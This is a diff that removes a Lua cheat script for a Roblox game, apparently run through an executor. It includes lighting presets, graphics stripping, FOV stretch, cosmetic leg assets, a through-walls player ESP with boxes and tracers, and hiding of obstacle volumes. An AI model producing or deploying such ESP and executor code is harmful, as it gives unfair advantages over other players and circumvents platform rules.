-            for _, v in ipairs(terrain:GetChildren()) do
-                if v:GetAttribute("_AdaptSky") then pcall(function() v:Destroy() end) end
-            end
-        end
-    end
-
-    _G._AdaptStartSky = function(mode)
-        _G._AdaptClearSky()
-        local L = Lighting
-        mode = mode or _G._AdaptSkyMode or "Off"
-        local preset = _G._AdaptSkyPresets[mode]
-        local c3 = function(t) return Color3.fromRGB(t[1], t[2], t[3]) end
-        if not preset or preset.kind == "off" then
-            pcall(function()
-                L.FogEnd = 100000; L.FogStart = 0; L.FogColor = Color3.fromRGB(192, 192, 192)
-                L.Brightness = 2; L.ClockTime = 14; L.GlobalShadows = true
-                L.Ambient = Color3.fromRGB(0, 0, 0); L.OutdoorAmbient = Color3.fromRGB(127, 127, 127)
-            end)
-            _G._AdaptSkyMode = "Off"; _G._VezyCustomSkyMode = "Off"
-            return
-        end
-        pcall(function()
-            L.FogEnd = 100000; L.FogStart = 0; L.FogColor = Color3.fromRGB(200, 200, 200)
-            L.ColorShift_Top = Color3.fromRGB(0, 0, 0); L.ColorShift_Bottom = Color3.fromRGB(0, 0, 0)
-            L.GlobalShadows = true; L.ClockTime = preset.clock or 14; L.Brightness = preset.brightness or 2
-            if preset.outAmb  then L.OutdoorAmbient = c3(preset.outAmb) end
-            if preset.ambient then L.Ambient        = c3(preset.ambient) end
-        end)
-        if preset.sky then
-            pcall(function()
-                local sky = Instance.new("Sky"); sky:SetAttribute("_AdaptSky", true)
-                if preset.sky.stars then sky.StarCount = preset.sky.stars end
-                if preset.sky.moon  then sky.MoonAngularSize = preset.sky.moon end
-                if preset.sky.sun   then sky.SunAngularSize  = preset.sky.sun end
-                if preset.sky.moonTex then sky.MoonTextureId = "rbxasset://sky/moon.jpg" end
-                sky.Parent = L
-            end)
-        end
-        if preset.atm then
-            pcall(function()
-                local atm = Instance.new("Atmosphere"); atm:SetAttribute("_AdaptSky", true)
-                atm.Density = preset.atm.dens or 0.3
-                atm.Color = c3(preset.atm.color); atm.Decay = c3(preset.atm.decay)
-                atm.Glare = preset.atm.glare or 1; atm.Haze = preset.atm.haze or 1
-                atm.Parent = L
-            end)
-        end
-        local terrain = workspace:FindFirstChildOfClass("Terrain")
-        if preset.clouds and terrain then
-            pcall(function()
-                local clouds = Instance.new("Clouds"); clouds:SetAttribute("_AdaptSky", true)
-                clouds.Cover = preset.clouds.cover or 0.5
-                clouds.Density = preset.clouds.dens or 0.5
-                clouds.Color = c3(preset.clouds.color); clouds.Parent = terrain
-            end)
-        end
-        _G._AdaptSkyMode = mode
-        _G._VezyCustomSkyMode = mode
-    end
-
-    _G._AdaptStopSky = function()
-        _G._AdaptClearSky()
-        pcall(function()
-            Lighting.ClockTime = 14; Lighting.Brightness = 2
-            Lighting.Ambient = Color3.fromRGB(0, 0, 0)
-            Lighting.OutdoorAmbient = Color3.fromRGB(127, 127, 127)
-        end)
-        _G._AdaptSkyMode = "Off"
-        _G._VezyCustomSkyMode = "Off"
-    end
-
-    _G._AdaptSkyApply = _G._AdaptStartSky
-    _G._AdaptSkyClear = _G._AdaptStopSky
-
-    _G.VezyApplyCustomSky = function(mode)
-        _G._VezyCustomSkyMode = mode or "Off"
-        _G._AdaptStartSky(_G._VezyCustomSkyMode)
-        if _G._VezyRefreshSkyTheme then pcall(_G._VezyRefreshSkyTheme) end
-    end
-
-    if _G._VezyCustomSkyMode and _G._VezyCustomSkyMode ~= "Off" then
-        pcall(_G._AdaptStartSky, _G._VezyCustomSkyMode)
-    end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsVisualRuntime and _G._VexDuelsVisualRuntime.Destroy then
-        pcall(_G._VexDuelsVisualRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local Util = _G._AdaptUtil or { antilag = false, potato = false, shiny = false,
-        stretch = false, fov = false }
-    _G._AdaptUtil = Util
-
-    do
-        if _G._AdaptAntiLagDescConn then
-            pcall(function() _G._AdaptAntiLagDescConn:Disconnect() end)
-        end
-        _G._AdaptAntiLagDescConn = nil
-        _G._AdaptAntiLagScanToken = {}
-        if type(_G._AdaptAntiLagHiddenObstacleVolumes) == "table" then
-            for part in pairs(_G._AdaptAntiLagHiddenObstacleVolumes) do
-                pcall(function() if part and part.Parent then part.LocalTransparencyModifier = 0 end end)
-            end
-        end
-
-        local defaults, terrainDefaults = {}, {}
-        local active, descConn = false, nil
-        local queue, queueHead, queueTail, queueRunning = {}, 1, 0, false
-        local hiddenObstacleVolumes = {}
-        _G._AdaptAntiLagHiddenObstacleVolumes = hiddenObstacleVolumes
-
-        local function isBaseObstacleVolume(obj)
-            if not obj:IsA("BasePart") then return false end
-            local events = workspace:FindFirstChild("Events")
-            if not events or not obj:IsDescendantOf(events) then return false end
-            local parent = obj.Parent
-            while parent and parent ~= events do
-                if parent.Name == "ObstacleVolumes" then return true end
-                parent = parent.Parent
-            end
-            return false
-        end
-
-        local function apply(obj)
-            pcall(function()
-                if obj:IsA("BasePart") then
-                    if isBaseObstacleVolume(obj) then
-                        if hiddenObstacleVolumes[obj] == nil then
-                            hiddenObstacleVolumes[obj] = obj.LocalTransparencyModifier
-                        end
-                        obj.LocalTransparencyModifier = 1
-                    end
-                    obj.Material = Enum.Material.Plastic
-                    obj.Reflectance = 0
-                    obj.CastShadow = false
-                elseif obj:IsA("Decal") or obj:IsA("Texture") then
-                    obj.Transparency = 1
-                elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Beam")
-                    or obj:IsA("Fire") or obj:IsA("Smoke") or obj:IsA("Sparkles") then
-                    obj.Enabled = false
-                elseif obj:IsA("PointLight") or obj:IsA("SpotLight") or obj:IsA("SurfaceLight") then
-                    obj.Enabled = false
-                elseif obj:IsA("AnimationController") or obj:IsA("Animator") then
-                    for _, track in ipairs(obj:GetPlayingAnimationTracks()) do
-                        pcall(function() track:Stop(0) end)
-                    end
-                end
-            end)
-        end
-
-        local function queueObject(obj)
-            if not active or not obj then return end
-            queueTail = queueTail + 1
-            queue[queueTail] = obj
-            if queueRunning then return end
-            queueRunning = true
-            local token = _G._AdaptAntiLagScanToken
-            task.spawn(function()
-                while active and token == _G._AdaptAntiLagScanToken and queueHead <= queueTail do
-                    local remaining = queueTail - queueHead + 1
-                    for _ = 1, math.min(80, remaining) do
-                        local nextObject = queue[queueHead]
-                        queue[queueHead] = nil
-                        queueHead = queueHead + 1
-                        if nextObject then apply(nextObject) end
-                    end
-                    task.wait()
-                end
-                if queueHead > queueTail then queue, queueHead, queueTail = {}, 1, 0 end
-                queueRunning = false
-            end)
-        end
-
-        _G._AdaptStartAntiLag = function()
-            active = true
-            queue, queueHead, queueTail = {}, 1, 0
-            _G._AdaptAntiLagScanToken = {}
-            local scanToken = _G._AdaptAntiLagScanToken
-
-            defaults.Brightness = defaults.Brightness or Lighting.Brightness
-            defaults.FogEnd = defaults.FogEnd or Lighting.FogEnd
-            defaults.FogStart = defaults.FogStart or Lighting.FogStart
-            defaults.Diffuse = defaults.Diffuse or Lighting.EnvironmentDiffuseScale
-            defaults.Specular = defaults.Specular or Lighting.EnvironmentSpecularScale
-            defaults.Ambient = defaults.Ambient or Lighting.Ambient
-
-            pcall(function()
-                Lighting.GlobalShadows = false
-                Lighting.FogEnd = 1e10
-                Lighting.FogStart = 1e10
-                Lighting.EnvironmentDiffuseScale = 0
-                Lighting.EnvironmentSpecularScale = 0
-                Lighting.Brightness = 1.5
-                Lighting.Ambient = Color3.fromRGB(60, 60, 60)
-            end)
-
-            pcall(function()
-                local terrain = workspace.Terrain
-                terrainDefaults.Decoration = terrainDefaults.Decoration ~= nil and terrainDefaults.Decoration or terrain.Decoration
-                terrainDefaults.WaterWaveSize = terrainDefaults.WaterWaveSize or terrain.WaterWaveSize
-                terrainDefaults.WaterWaveSpeed = terrainDefaults.WaterWaveSpeed or terrain.WaterWaveSpeed
-                terrainDefaults.WaterReflectance = terrainDefaults.WaterReflectance or terrain.WaterReflectance
-                terrainDefaults.WaterTransparency = terrainDefaults.WaterTransparency or terrain.WaterTransparency
-                terrain.Decoration = false
-                terrain.WaterWaveSize = 0
-                terrain.WaterWaveSpeed = 0
-                terrain.WaterReflectance = 0
-                terrain.WaterTransparency = 1
-            end)
-            pcall(function()
-                settings().Rendering.QualityLevel = Enum.QualityLevel.Level01
-                settings().Rendering.MeshPartDetailLevel = Enum.MeshPartDetailLevel.Level01
-            end)
-            for _, effect in ipairs(Lighting:GetChildren()) do
-                pcall(function()
-                    if effect:IsA("BlurEffect") or effect:IsA("SunRaysEffect") or effect:IsA("ColorCorrectionEffect")
-                        or effect:IsA("BloomEffect") or effect:IsA("DepthOfFieldEffect") then
-                        effect.Enabled = false
-                    end
-                end)
-            end
-            task.spawn(function()
-                for index, obj in ipairs(workspace:GetDescendants()) do
-                    if not active or scanToken ~= _G._AdaptAntiLagScanToken then return end
-                    apply(obj)
-                    if index % 200 == 0 then task.wait() end
-                end
-            end)
-            if descConn then descConn:Disconnect() end
-            descConn = workspace.DescendantAdded:Connect(function(obj)
-                if active then queueObject(obj) end
-            end)
-            _G._AdaptAntiLagDescConn = descConn
-        end
-
-        _G._AdaptStopAntiLag = function()
-            active = false
-            _G._AdaptAntiLagScanToken = {}
-            queue, queueHead, queueTail = {}, 1, 0
-            if descConn then descConn:Disconnect(); descConn = nil end
-            _G._AdaptAntiLagDescConn = nil
-            for part, originalTransparency in pairs(hiddenObstacleVolumes) do
-                pcall(function()
-                    if part and part.Parent then part.LocalTransparencyModifier = originalTransparency end
-                end)
-            end
-            table.clear(hiddenObstacleVolumes)
-            pcall(function()
-                Lighting.GlobalShadows = true
-                if defaults.Brightness ~= nil then Lighting.Brightness = defaults.Brightness end
-                if defaults.FogEnd ~= nil then Lighting.FogEnd = defaults.FogEnd end
-                if defaults.FogStart ~= nil then Lighting.FogStart = defaults.FogStart end
-                if defaults.Diffuse ~= nil then Lighting.EnvironmentDiffuseScale = defaults.Diffuse end
-                if defaults.Specular ~= nil then Lighting.EnvironmentSpecularScale = defaults.Specular end
-                if defaults.Ambient ~= nil then Lighting.Ambient = defaults.Ambient end
-                local terrain = workspace.Terrain
-                if terrainDefaults.Decoration ~= nil then terrain.Decoration = terrainDefaults.Decoration end
-                if terrainDefaults.WaterWaveSize ~= nil then terrain.WaterWaveSize = terrainDefaults.WaterWaveSize end
-                if terrainDefaults.WaterWaveSpeed ~= nil then terrain.WaterWaveSpeed = terrainDefaults.WaterWaveSpeed end
-                if terrainDefaults.WaterReflectance ~= nil then terrain.WaterReflectance = terrainDefaults.WaterReflectance end
-                if terrainDefaults.WaterTransparency ~= nil then terrain.WaterTransparency = terrainDefaults.WaterTransparency end
-                for _, effect in ipairs(Lighting:GetChildren()) do
-                    pcall(function()
-                        if effect:IsA("BlurEffect") or effect:IsA("SunRaysEffect") or effect:IsA("ColorCorrectionEffect")
-                            or effect:IsA("BloomEffect") or effect:IsA("DepthOfFieldEffect") then
-                            effect.Enabled = true
-                        end
-                    end)
-                end
-            end)
-        end
-    end
-
-    do
-        _G._AdaptStartVisualStrip = function()
-            if _G._AdaptVisualStripOn then return end
-            _G._AdaptVisualStripOn = true
-            _G._AdaptVisualStripConnections = _G._AdaptVisualStripConnections or {}
-            for _, conn in ipairs(_G._AdaptVisualStripConnections) do pcall(function() conn:Disconnect() end) end
-            _G._AdaptVisualStripConnections = {}
-
-            local function isBrainrotVisual(obj)
-                local heldTool = obj:FindFirstAncestorOfClass("Tool")
-                if heldTool and LP.Character and obj:IsDescendantOf(LP.Character)
-                    and LP:GetAttribute("Stealing") == true then
-                    return true
-                end
-                for _, player in ipairs(Players:GetPlayers()) do
-                    if player.Character and obj:IsDescendantOf(player.Character) then return false end
-                end
-                local current = obj
-                local inAnimalPodiums, animatedModel = false, false
-                for _ = 1, 10 do
-                    if not current then break end
-                    local name = string.lower(current.Name or "")
-                    if string.find(name, "brainrot", 1, true) then return true end
-                    if name == "animalpodiums" then inAnimalPodiums = true end
-                    if current:IsA("Model") and (current:FindFirstChildOfClass("AnimationController")
-                        or current:FindFirstChildOfClass("Animator")) then
-                        animatedModel = true
-                    end
-                    current = current.Parent
-                end
-                return inAnimalPodiums and animatedModel
-            end
-
-            local function strip(obj)
-                if not _G._AdaptVisualStripOn then return end
-                pcall(function()
-                    local brainrotVisual = isBrainrotVisual(obj)
-                    if obj:IsA("BasePart") then
-                        if not brainrotVisual then
-                            obj.Material = Enum.Material.SmoothPlastic
-                            obj.MaterialVariant = ""
-                        end
-                        obj.Reflectance = 0
-                        obj.CastShadow = false
-                        local partName = string.lower(obj.Name or "")
-                        if obj:FindFirstChildWhichIsA("Light", true) or string.find(partName, "light", 1, true)
-                            or string.find(partName, "lamp", 1, true) then
-                            obj.LocalTransparencyModifier = 1
-                        end
-                        if obj:FindFirstAncestorOfClass("Accessory") then
-                            obj.LocalTransparencyModifier = 1
-                        end
-                    elseif obj:IsA("Shirt") or obj:IsA("Pants") or obj:IsA("ShirtGraphic") or obj:IsA("CharacterMesh") then
-                        obj:Destroy()
-                    elseif obj:IsA("FaceControls") then
-                        obj:Destroy()
-                    elseif obj:IsA("Decal") or obj:IsA("Texture") or obj:IsA("SurfaceAppearance") then
-                        if not brainrotVisual then obj:Destroy() end
-                    elseif obj:IsA("SpecialMesh") then
-                        if not brainrotVisual then obj.TextureId = "" end
-                    elseif obj:IsA("Animator") then
-                        local model = obj:FindFirstAncestorOfClass("Model")
-                        if not (model and Players:GetPlayerFromCharacter(model)) then
-                            for _, track in ipairs(obj:GetPlayingAnimationTracks()) do
-                                pcall(function() track:Stop(0); track:AdjustSpeed(0) end)
-                            end
-                            table.insert(_G._AdaptVisualStripConnections, obj.AnimationPlayed:Connect(function(track)
-                                if _G._AdaptVisualStripOn then pcall(function() track:Stop(0); track:AdjustSpeed(0) end) end
-                            end))
-                        end
-                    elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Beam") or obj:IsA("Smoke")
-                        or obj:IsA("Fire") or obj:IsA("Sparkles") or obj:IsA("Highlight") then
-                        if obj.Name ~= "AdaptESP_HL" then obj:Destroy() end
-                    elseif obj:IsA("Light") then
-                        local sourcePart = obj:FindFirstAncestorWhichIsA("BasePart")
-                        if sourcePart then sourcePart.LocalTransparencyModifier = 1 end
-                        obj:Destroy()
-                    elseif obj:IsA("ImageLabel") or obj:IsA("ImageButton") then
-                        obj.Image = ""
-                    elseif obj:IsA("Sky") or obj:IsA("Atmosphere") or obj:IsA("Clouds") or obj:IsA("PostEffect") then
-                        if not obj:GetAttribute("_AdaptSky") then obj:Destroy() end
-                    end
-                end)
-            end
-
-            pcall(function()
-                Lighting.GlobalShadows = false
-                Lighting.EnvironmentDiffuseScale = 0
-                Lighting.EnvironmentSpecularScale = 0
-                Lighting.FogStart = 1e9
-                Lighting.FogEnd = 1e9
-                local terrain = workspace:FindFirstChildOfClass("Terrain")
-                if terrain then
-                    terrain.Decoration = false
-                    terrain.WaterWaveSize = 0
-                    terrain.WaterWaveSpeed = 0
-                    terrain.WaterReflectance = 0
-                    terrain.WaterTransparency = 1
-                end
-                for _, effect in ipairs(Lighting:GetDescendants()) do strip(effect) end
-            end)
-
-            task.spawn(function()
-                for index, obj in ipairs(workspace:GetDescendants()) do
-                    if not _G._AdaptVisualStripOn then return end
-                    strip(obj)
-                    if index % 200 == 0 then task.wait() end
-                end
-            end)
-            table.insert(_G._AdaptVisualStripConnections, workspace.DescendantAdded:Connect(function(obj)
-                task.defer(strip, obj)
-            end))
-            table.insert(_G._AdaptVisualStripConnections, Lighting.DescendantAdded:Connect(function(obj)
-                task.defer(strip, obj)
-            end))
-        end
-
-        _G._AdaptStopVisualStrip = function()
-            _G._AdaptVisualStripOn = false
-            for _, conn in ipairs(_G._AdaptVisualStripConnections or {}) do pcall(function() conn:Disconnect() end) end
-            _G._AdaptVisualStripConnections = {}
-        end
-    end
-
-    local _stretchConn, _fovConn
-
-    local function startStretch()
-        Util.stretch = true
-        if _stretchConn then _stretchConn:Disconnect(); _stretchConn = nil end
-        _G._VynxStretchValue = math.clamp(tonumber(_G._VynxStretchValue) or 0.70, 0.3, 1.0)
-        _stretchConn = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if not Util.stretch then return end
-            local cam = workspace.CurrentCamera
-            if not cam then return end
-            local value = math.clamp(tonumber(_G._VynxStretchValue) or 0.70, 0.3, 1.0)
-            pcall(function()
-                local wantFov = math.clamp(tonumber(_G._VezyStretchFOV) or 120, 70, 120)
-                if cam.FieldOfView ~= wantFov then cam.FieldOfView = wantFov end
-                cam.CFrame = cam.CFrame * CFrame.new(0, 0, 0, 1, 0, 0, 0, value, 0, 0, 0, 1)
-            end)
-        end))
-    end
-    local function stopStretch()
-        Util.stretch = false
-        if _stretchConn then _stretchConn:Disconnect(); _stretchConn = nil end
-        pcall(function() workspace.CurrentCamera.FieldOfView = 70 end)
-    end
-
-    local function startFov()
-        Util.fov = true
-        if _fovConn then _fovConn:Disconnect(); _fovConn = nil end
-        _fovConn = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if not Util.fov then return end
-            local c = workspace.CurrentCamera
-            local want = math.clamp(tonumber(_G._VezyCustomFOV) or 120, 70, 120)
-            if c and c.FieldOfView ~= want then pcall(function() c.FieldOfView = want end) end
-        end))
-    end
-    local function stopFov()
-        Util.fov = false
-        if _fovConn then _fovConn:Disconnect(); _fovConn = nil end
-        pcall(function() workspace.CurrentCamera.FieldOfView = 70 end)
-    end
-
-    _G.VezyEnableFOV          = startFov
-    _G.VezyDisableFOV         = stopFov
-    _G._VynxEnableStretchRez  = startStretch
-    _G._VynxDisableStretchRez = stopStretch
-
-    local function setNoCamCollision(on)
-        pcall(function()
-            LP.DevCameraOcclusionMode = on and Enum.DevCameraOcclusionMode.Invisicam
-                or Enum.DevCameraOcclusionMode.Zoom
-        end)
-    end
-    enableNoCameraCollision  = function() setNoCamCollision(true)  end
-    disableNoCameraCollision = function() setNoCamCollision(false) end
-
-    local function setHeadless(character, enabled)
-        local head = character and character:FindFirstChild("Head")
-        if not head then return end
-        local transparency = enabled and 1 or 0
-        head.Transparency = transparency
-        head.LocalTransparencyModifier = transparency
-        for _, object in ipairs(head:GetChildren()) do
-            if object:IsA("Decal") or object:IsA("Texture") or object:IsA("BasePart") then
-                object.Transparency = transparency
-                if object:IsA("BasePart") then object.LocalTransparencyModifier = transparency end
-            end
-        end
-    end
-    _G._KawatanSetHeadless = setHeadless
-
-    _G._RaVeKorbloxMode = _G._RaVeKorbloxMode or "Off"
-    _G._RaVeKorbloxAssets = {
-        ["Left Leg"] = {
-            id = "rbxassetid://139607673",
-            targetBodyPart = "LeftUpperLeg",
-            partsToHide = {"LeftUpperLeg", "LeftLowerLeg", "LeftFoot"},
-            scale = Vector3.new(1, 1, 1),
-            audio = "rbxassetid://87998522263554",
-            offset = CFrame.new(0, 0, 0) * CFrame.Angles(0, 0, 0),
-        },
-        ["Right Leg"] = {
-            id = "rbxassetid://139607718",
-            targetBodyPart = "RightUpperLeg",
-            partsToHide = {"RightUpperLeg", "RightLowerLeg", "RightFoot"},
-            scale = Vector3.new(1, 1, 1),
-            audio = "rbxassetid://135315310485417",
-            offset = CFrame.new(0, 0, 0) * CFrame.Angles(0, 0, 0),
-        },
-    }
-
-    _G._RaVeClearKorblox = function()
-        local character = LP.Character
-        if not character then return end
-        for _, name in ipairs({
-            "Korblox_LeftLeg", "Korblox_RightLeg",
-            "RaVeKorblox_Left", "RaVeKorblox_Right",
-        }) do
-            local old = character:FindFirstChild(name)
-            if old then pcall(function() old:Destroy() end) end
-        end
-        for _, name in ipairs({
-            "LeftUpperLeg", "LeftLowerLeg", "LeftFoot",
-            "RightUpperLeg", "RightLowerLeg", "RightFoot",
-        }) do
-            local limb = character:FindFirstChild(name)
-            if limb and limb:IsA("BasePart") then
-                limb.Transparency = 0
-                limb.LocalTransparencyModifier = 0
-            end
-        end
-    end
-
-    _G._RaVeAttachKorblox = function(itemName)
-        local config = _G._RaVeKorbloxAssets[itemName]
-        local character = LP.Character
-        if not config or not character then return false, "No character" end
-        local targetPart = character:FindFirstChild(config.targetBodyPart)
-        if not targetPart then return false, "Target part missing" end
-
-        local oldAsset = character:FindFirstChild("Korblox_" .. itemName:gsub("%s+", ""))
-        if oldAsset then oldAsset:Destroy() end
-
-        for _, partName in ipairs(config.partsToHide) do
-            local limb = character:FindFirstChild(partName)
-            if limb and limb:IsA("BasePart") then
-                limb.Transparency = 1
-            end
-        end
-
-        local success, objects = pcall(function() return game:GetObjects(config.id) end)
-        if not success or not objects or #objects == 0 then
-            return false, "Asset fetch failed"
-        end
-        local assetModel = objects[1]
-        assetModel.Name = "Korblox_" .. itemName:gsub("%s+", "")
-        local mainMesh = assetModel:IsA("BasePart") and assetModel or assetModel:FindFirstChildWhichIsA("BasePart", true)
-        if not mainMesh then
-            pcall(function() assetModel:Destroy() end)
-            return false, "No MeshPart in asset"
-        end
-
-        mainMesh.Size = mainMesh.Size * config.scale
-        mainMesh.CanCollide = false
-        mainMesh.CanTouch = false
-        mainMesh.CanQuery = false
-        mainMesh.Massless = true
-        mainMesh.CFrame = targetPart.CFrame * config.offset
-        local weld = Instance.new("WeldConstraint")
-        weld.Part0 = targetPart
-        weld.Part1 = mainMesh
-        weld.Parent = mainMesh
-        assetModel.Parent = character
-
-        if config.audio then
-            local sound = Instance.new("Sound")
-            sound.SoundId = config.audio
-            sound.Volume = 0.5
-            sound.Parent = mainMesh
-            sound:Play()
-            game:GetService("Debris"):AddItem(sound, 3)
-        end
-        return true, nil
-    end
-
-    _G._RaVeApplyKorblox = function(mode)
-        if mode == "Left Leg" then mode = "Left" elseif mode == "Right Leg" then mode = "Right" end
-        mode = (mode == "Left" or mode == "Right" or mode == "Both") and mode or "Off"
-        _G._RaVeClearKorblox()
-        _G._RaVeKorbloxMode = mode
-        if mode == "Left" or mode == "Both" then pcall(_G._RaVeAttachKorblox, "Left Leg") end
-        if mode == "Right" or mode == "Both" then pcall(_G._RaVeAttachKorblox, "Right Leg") end
-    end
-
-    local startShiny, stopShiny
-    do
-        _G.AceShinyGraphics = _G.AceShinyGraphics
-            or { shinyEnabled = false, runtimeOn = false, shinyConns = {}, shinyOriginals = {} }
-        local SH = _G.AceShinyGraphics
-        for _, conn in ipairs(SH.shinyConns or {}) do pcall(function() conn:Disconnect() end) end
-        SH.shinyConns = {}
-        SH.shinyOriginals = SH.shinyOriginals or {}
-        SH.runtimeOn = false
-        SH.shinyEnabled = false
-
-        local function shinePart(obj)
-            pcall(function()
-                if obj:IsA("BasePart") then
-                    SH.shinyOriginals[obj] = SH.shinyOriginals[obj]
-                        or { Material = obj.Material, Reflectance = obj.Reflectance, CastShadow = obj.CastShadow }
-                    obj.Material = Enum.Material.SmoothPlastic
-                    obj.Reflectance = 0.75
-                    obj.CastShadow = false
-                end
-            end)
-        end
-        local function effect(class, name)
-            local inst = Lighting:FindFirstChild(name)
-            if inst and not inst:IsA(class) then
-                pcall(function() inst:Destroy() end)
-                inst = nil
-            end
-            if not inst then
-                inst = Instance.new(class)
-                inst.Name = name
-                inst.Parent = Lighting
-            end
-            return inst
-        end
-        local function applyEffects()
-            local bloom = effect("BloomEffect", "AceShinyBloom")
-            bloom.Intensity, bloom.Size, bloom.Threshold, bloom.Enabled = 1.6, 52, 0.75, true
-            local rays = effect("SunRaysEffect", "AceShinySunRays")
-            rays.Intensity, rays.Spread, rays.Enabled = 0.55, 1, true
-            local cc = effect("ColorCorrectionEffect", "AceShinyColorCorrection")
-            cc.Saturation, cc.Contrast, cc.Brightness, cc.Enabled = 0.9, 0.22, 0.07, true
-        end
-
-        startShiny = function()
-            Util.shiny = true
-            SH.shinyEnabled = true
-            if SH.runtimeOn then pcall(applyEffects); return end
-            SH.runtimeOn = true
-            for _, obj in ipairs(workspace:GetDescendants()) do shinePart(obj) end
-            for _, conn in ipairs(SH.shinyConns) do pcall(function() conn:Disconnect() end) end
-            SH.shinyConns = {}
-            table.insert(SH.shinyConns, workspace.DescendantAdded:Connect(function(obj)
-                if SH.shinyEnabled then shinePart(obj) end
-            end))
-            pcall(applyEffects)
-        end
-
-        stopShiny = function()
-            Util.shiny = false
-            SH.shinyEnabled = false
-            SH.runtimeOn = false
-            for _, conn in ipairs(SH.shinyConns) do pcall(function() conn:Disconnect() end) end
-            SH.shinyConns = {}
-            for obj, saved in pairs(SH.shinyOriginals) do
-                pcall(function()
-                    obj.Material = saved.Material
-                    obj.Reflectance = saved.Reflectance
-                    obj.CastShadow = saved.CastShadow
-                end)
-            end
-            SH.shinyOriginals = {}
-            for _, name in ipairs({"AceShinyBloom", "AceShinySunRays", "AceShinyColorCorrection"}) do
-                local inst = Lighting:FindFirstChild(name)
-                if inst then pcall(function() inst:Destroy() end) end
-            end
-        end
-    end
-
-    do
-        _G._RaVeDarkMode = _G._RaVeDarkMode or { enabled = false, saved = nil }
-        if type(_G._RaVeDarkLevel) ~= "number" then _G._RaVeDarkLevel = 2 end
-
-        _G._RaVeSetDarkLevel = function(value)
-            _G._RaVeDarkLevel = math.clamp(tonumber(value) or 2, 0.5, 6)
-            if _G._RaVeDarkMode and _G._RaVeDarkMode.enabled then
-                pcall(function() Lighting.ExposureCompensation = -_G._RaVeDarkLevel end)
-            end
-        end
-
-        _G._RaVeSetDarkMode = function(on)
-            local state = _G._RaVeDarkMode
-            if on == true then
-                if not state.saved then
-                    state.saved = {
-                        brightness = Lighting.Brightness,
-                        clock = Lighting.ClockTime,
-                        outdoor = Lighting.OutdoorAmbient,
-                        exposure = Lighting.ExposureCompensation,
-                    }
-                end
-                state.enabled = true
-                pcall(function()
-                    local sky = Lighting:FindFirstChild("RaVeDarkModeSky")
-                    if not sky or not sky:IsA("Sky") then
-                        if sky then sky:Destroy() end
-                        sky = Instance.new("Sky")
-                        sky.Name = "RaVeDarkModeSky"
-                    end
-                    sky.SkyboxBk = "rbxassetid://159454299"
-                    sky.SkyboxDn = "rbxassetid://159454296"
-                    sky.SkyboxFt = "rbxassetid://159454293"
-                    sky.SkyboxLf = "rbxassetid://159454286"
-                    sky.SkyboxRt = "rbxassetid://159454289"
-                    sky.SkyboxUp = "rbxassetid://159454291"
-                    sky.Parent = Lighting
-                    Lighting.Brightness = 0
-                    Lighting.ClockTime = 0
-                    Lighting.ExposureCompensation = -(_G._RaVeDarkLevel or 2)
-                    Lighting.OutdoorAmbient = Color3.fromRGB(0, 0, 0)
-                end)
-                return
-            end
-            state.enabled = false
-            pcall(function()
-                local sky = Lighting:FindFirstChild("RaVeDarkModeSky")
-                if sky then sky:Destroy() end
-                local saved = state.saved
-                if saved then
-                    Lighting.Brightness = saved.brightness
-                    Lighting.ClockTime = saved.clock
-                    Lighting.ExposureCompensation = saved.exposure
-                    Lighting.OutdoorAmbient = saved.outdoor
-                end
-            end)
-            state.saved = nil
-        end
-    end
-
-    do
-        _G._AdaptESPColor = _G._VexDuelsAccent or ACC
-        _G._AdaptESPEnabled = _G._VynxAuraESP == true
-        _G._AdaptESPShowBox = _G._VynxBoxedESP == true
-        if type(_G._AdaptESPBoxFill) ~= "number" then _G._AdaptESPBoxFill = 0.72 end
-        _G._AdaptESPShowTracer = _G._VynxShowTracker == true
-
-        local espData = {}
-        local espSG = Instance.new("ScreenGui")
-        espSG.Name = "AdaptESP_Visual"
-        espSG.ResetOnSpawn = false
-        espSG.IgnoreGuiInset = true
-        espSG.DisplayOrder = -1000
-        pcall(function() espSG.Parent = (gethui and gethui()) or game:GetService("CoreGui") end)
-        if not espSG.Parent then espSG.Parent = LP:WaitForChild("PlayerGui") end
-
-        local function attachHL(player, char)
-            if not char then return end
-            local old = char:FindFirstChild("AdaptESP_HL"); if old then old:Destroy() end
-            local col = _G._AdaptESPColor
-            local hl = Instance.new("Highlight")
-            hl.Name = "AdaptESP_HL"
-            hl.FillColor = col; hl.OutlineColor = col
-            hl.FillTransparency = 0.4; hl.OutlineTransparency = 1
-            hl.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
-            hl.Enabled = _G._AdaptESPEnabled
-            hl.Adornee = char; hl.Parent = char
-            return hl
-        end
-
-        local function buildVisuals(player)
-            local col = _G._AdaptESPColor
-            local box = Instance.new("Frame", espSG)
-            box.Name = "ESP_BOX_" .. player.Name
-            box.BackgroundColor3 = col
-            box.BackgroundTransparency = 1
-            box.BorderSizePixel = 0
-            box.Visible = false; box.ZIndex = 9999
-            local boxSt = Instance.new("UIStroke", box)
-            boxSt.Color = col; boxSt.Thickness = 1.5
-            boxSt.Transparency = 0.1
-            boxSt.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-
-            local tracer = Instance.new("Frame", espSG)
-            tracer.Name = "ESP_TRACER_" .. player.Name
-            tracer.AnchorPoint = Vector2.new(0.5, 0.5)
-            tracer.BackgroundColor3 = col
-            tracer.BackgroundTransparency = 0.05
-            tracer.BorderSizePixel = 0; tracer.Visible = false; tracer.ZIndex = 9998
-
-            local offscreen = Instance.new("TextLabel", espSG)
-            offscreen.Name = "ESP_DIRECTION_" .. player.Name
-            offscreen.AnchorPoint = Vector2.new(0.5, 0.5)
-            offscreen.Size = UDim2.fromOffset(24, 24)
-            offscreen.BackgroundTransparency = 1
-            offscreen.Text = utf8.char(0x25B2)
-            offscreen.TextColor3 = col
-            offscreen.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-            offscreen.TextStrokeTransparency = 0.1
-            offscreen.Font = Enum.Font.GothamBlack
-            offscreen.TextSize = 21
-            offscreen.Visible = false
-            offscreen.ZIndex = 10002
-
-            return box, tracer, offscreen
-        end
-
